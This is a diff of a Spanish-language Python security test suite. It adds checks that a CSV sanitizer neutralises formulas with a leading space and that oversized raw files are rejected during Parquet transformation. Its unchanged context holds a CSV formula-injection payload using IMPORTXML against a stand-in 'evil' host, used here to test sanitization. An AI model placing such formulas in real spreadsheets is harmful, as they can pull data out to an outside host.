@@ -67,6 +67,7 @@ def test_owasp_a01_quarantines_hive_partition_path_injection(tmp_path: Path) -> 
 def test_owasp_a03_csv_formula_injection_sanitized(tmp_path: Path) -> None:
     """CWE-1236: neutraliza fórmulas peligrosas al exportar cuarentena a CSV."""
     assert sanitize_csv_value("=IMPORTXML(\"http://evil\",\"//a\")").startswith("'=")
+    assert sanitize_csv_value(" =1+1") == "' =1+1"
     assert sanitize_csv_value("+1+1") == "'+1+1"
     assert sanitize_csv_value("-1") == "-1"
 
@@ -93,6 +94,10 @@ def test_owasp_a04_rejects_oversized_source_file(tmp_path: Path) -> None:
 
     with pytest.raises(IngestError, match="excede el límite permitido"):
         ingest_to_raw(big_csv, storage, max_file_size_mb=1)
+
+    storage.upload_bytes("raw/orders/ingestion_date=2025-03-01/huge.csv", b"a" * (2 * 1024 * 1024))
+    with pytest.raises(ValueError, match="excede el límite permitido"):
+        transform_raw_to_parquet(storage, max_file_size_mb=1)
 
 
 def test_owasp_a05_container_hardening_and_least_privilege_scripts() -> None:
